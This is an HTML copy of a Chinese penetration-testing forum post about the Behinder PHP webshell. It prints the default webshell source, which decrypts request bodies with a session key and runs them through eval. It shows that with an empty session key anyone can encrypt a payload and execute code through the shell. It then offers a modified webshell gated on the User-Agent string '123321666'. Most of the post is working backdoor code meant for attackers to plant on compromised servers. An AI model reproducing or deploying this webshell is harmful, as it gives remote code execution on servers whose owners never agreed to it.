@@ -1,0 +1,235 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>冰蝎马 那可有可无的密码 -- 在爆菊的路上越走越远</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>冰蝎马 那可有可无的密码 -- 在爆菊的路上越走越远</h1>
+
+<div class="meta">
+
+作者：kl_520
+
+<br>
+
+发布时间：2020-05-09 17:08:42
+
+<br>
+
+浏览：15112
+
+&nbsp;&nbsp;
+
+评论：49
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">冰蝎马 那可有可无的密码 -- 在爆菊的路上越走越远</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-05-09 17:08:42</span>
+<span class="meta_comments"><a href="articles-56337.html#comments">49</a></span>
+                        <span class="meta_author"><a href="members-profile-7785.html" title="kl_520" rel="author" class="article-meta-data"><i class="fa fa-user"></i>kl_520</a></span>
+                        <span class="meta_eyes">15112</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<font color="Red"><font size="5">冰蝎马 那可有可无的密码 -- 在爆菊的路上越走越远</font></font><br>
+<br>
+<font size="5">下面这个是默认的冰蝎马：</font><div id="code0"><pre><code class="php">&lt;?php<br>
+@error_reporting(0);<br>
+session_start();<br>
+if (isset($_GET['pass']))<br>
+{<br>
+&nbsp; &nbsp; $key=substr(md5(uniqid(rand())),16);<br>
+&nbsp; &nbsp; $_SESSION['k']=$key;<br>
+&nbsp; &nbsp; print $key;<br>
+}<br>
+else<br>
+{<br>
+&nbsp; &nbsp; $key=$_SESSION['k'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $post=file_get_contents("php://input").'';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(!extension_loaded('openssl'))<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $t="base64_"."decode";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $post=$t($post."");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; for($i=0;$i&lt;strlen($post);$i++) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;$post[$i] = $post[$i]^$key[$i+1&amp;15]; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; else<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $post=openssl_decrypt($post, "AES128", $key);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; $arr=explode('|',$post);<br>
+&nbsp; &nbsp; $func=$arr[0];<br>
+&nbsp; &nbsp; $params=$arr[1];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; @eval($params);<br>
+}<br>
+?&gt;</code></pre></div><font size="5">当 有get有参数pass时，随机一个密码给session[k]并打印出来</font><div id="code1"><pre><code class="php">if (isset($_GET['pass']))<br>
+{<br>
+&nbsp; &nbsp; $key=substr(md5(uniqid(rand())),16);<br>
+&nbsp; &nbsp; $_SESSION['k']=$key;<br>
+&nbsp; &nbsp; print $key;<br>
+}</code></pre></div><font size="5">如果get没有参数pass时，读取session[k] 来当作解密的密钥，接收 put 的数据，解密然后通过 | 分割执行。</font><div id="code2"><pre><code class="php">{<br>
+&nbsp; &nbsp; $key=$_SESSION['k'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $post=file_get_contents("php://input").'';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(!extension_loaded('openssl'))<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $t="base64_"."decode";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $post=$t($post."");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; for($i=0;$i&lt;strlen($post);$i++) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;$post[$i] = $post[$i]^$key[$i+1&amp;15]; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; else<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $post=openssl_decrypt($post, "AES128", $key);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; $arr=explode('|',$post);<br>
+&nbsp; &nbsp; $func=$arr[0];<br>
+&nbsp; &nbsp; $params=$arr[1];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; @eval($params);<br>
+}</code></pre></div><font size="5">如果我刚开始 不访问 shell.php?pass=1 那么seesion[k]就不会被赋值，也就是空。<br>
+我直接 通过 openssl_encrypt('|phpinfo();','AES128','');&nbsp;&nbsp;加密phpinfo。// key值 为空<br>
+然后echo 加密后的值，post 提交给冰蝎马。那么phpinfo();也会被执行成功。<br>
+造成我即使不知道密码我也能连接你的shell。<br>
+<br>
+ 然后 稍微改一下 加一个 认证就好了。。。<br>
+我这里用ua做的认证，或者其他的也好。<br>
+使用方法就是 连接的时候把UA设置成：123321666 就可以了<br>
+</font><div id="code3"><pre><code class="php">&lt;?php<br>
+@error_reporting(0);<br>
+session_start();<br>
+if (isset($_GET['pass']))<br>
+{<br>
+&nbsp; &nbsp; $key=substr(md5(uniqid(rand())),16);<br>
+&nbsp; &nbsp; $_SESSION['k']=$key;<br>
+&nbsp; &nbsp; print $key;<br>
+}<br>
+else<br>
+{<br>
+&nbsp; &nbsp; $key=$_SESSION['k'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $post=file_get_contents("php://input").'';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(!extension_loaded('openssl'))<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $t="base64_"."decode";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $post=$t($post."");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; for($i=0;$i&lt;strlen($post);$i++) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp;&nbsp;$post[$i] = $post[$i]^$key[$i+1&amp;15]; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; else<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $post=openssl_decrypt($post, "AES128", $key);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+if($_SERVER['HTTP_USER_AGENT'] == '123321666'){<br>
+&nbsp; &nbsp; $arr=explode('|',$post);<br>
+&nbsp; &nbsp; $func=$arr[0];<br>
+&nbsp; &nbsp; $params=$arr[1];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; @eval($params);<br>
+}<br>
+}<br>
+?&gt;</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/77/85_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-7785.html"><span>kl_520</span></a><span class="posts">52篇文章</span><span class="posts">897篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"><font color="Red"><strong>接地气的小跑腿。 --傀儡</strong></font></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
